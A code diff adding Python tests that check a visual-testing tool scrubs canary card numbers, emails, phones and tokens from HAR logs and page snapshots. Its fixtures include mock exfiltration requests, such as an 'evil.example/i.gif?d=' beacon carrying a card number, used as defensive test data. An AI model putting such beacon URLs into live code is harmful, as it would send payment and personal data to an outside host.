@@ -161,3 +161,69 @@ def test_har_scrubbing_removes_secrets():
     assert REDACTED in scrubbed
     assert "*/*" in scrubbed
     assert b"secret" not in scrub_har_bytes(json.dumps(har).encode())
+
+
+def test_har_urls_lose_secrets_and_canary_values():
+    from blink_visual.canary import Canary
+
+    canary = Canary.generate()
+    values = canary.stored_redactions()
+    har = {
+        "log": {
+            "pages": [{"title": f"https://shop.example/__lab/canary?pan={canary.pan}"}],
+            "entries": [
+                {
+                    "request": {
+                        "url": f"https://evil.example/c?d={canary.pan}&e={canary.email}",
+                        "queryString": [
+                            {"name": "d", "value": canary.pan},
+                            {"name": "p", "value": canary.phone},
+                        ],
+                        "headers": [{"name": "Referer", "value": f"x?{canary.token}"}],
+                    },
+                    "response": {
+                        "redirectURL": f"/next?n={canary.name.replace(' ', '%20')}",
+                        "headers": [],
+                    },
+                }
+            ],
+        }
+    }
+    text = json.dumps(scrub_har(har, values=values))
+    for value in (canary.pan, canary.phone, canary.phone.lstrip("+"), canary.token):
+        assert value not in text
+    assert "https://evil.example/c?d=" + REDACTED in text
+
+
+def test_snapshot_urls_lose_canary_values(tmp_path):
+    from dataclasses import replace
+
+    from blink_visual.canary import Canary
+    from blink_visual.capture.browser import redact_snapshot_urls
+    from blink_visual.capture.models import (
+        JourneyRecord,
+        JourneyState,
+        JourneyStepRecord,
+        RequestRecord,
+    )
+
+    canary = Canary.generate()
+    with Store(tmp_path / ".blink") as store:
+        snap = make_snapshot(store)
+    leaky = f"https://shop.example/__lab/canary?pan={canary.pan}"
+    snap = replace(
+        snap,
+        final_url=f"https://shop.example/thanks?t={canary.token}",
+        requests=(
+            RequestRecord(leaky, "GET", "document"),
+            RequestRecord(f"https://evil.example/i.gif?d={canary.pan}", "GET", "image", leaky),
+        ),
+        journey=JourneyRecord(
+            steps=(JourneyStepRecord(1, "goto", "goto /x", "ok", url=leaky),),
+            states=(JourneyState("payment", leaky),),
+        ),
+    )
+    text = dumps(redact_snapshot_urls(snap, canary.stored_redactions()))
+    assert canary.pan not in text and canary.token not in text
+    assert "https://evil.example/i.gif?d=" + REDACTED in text
+    assert redact_snapshot_urls(snap, ()) is snap
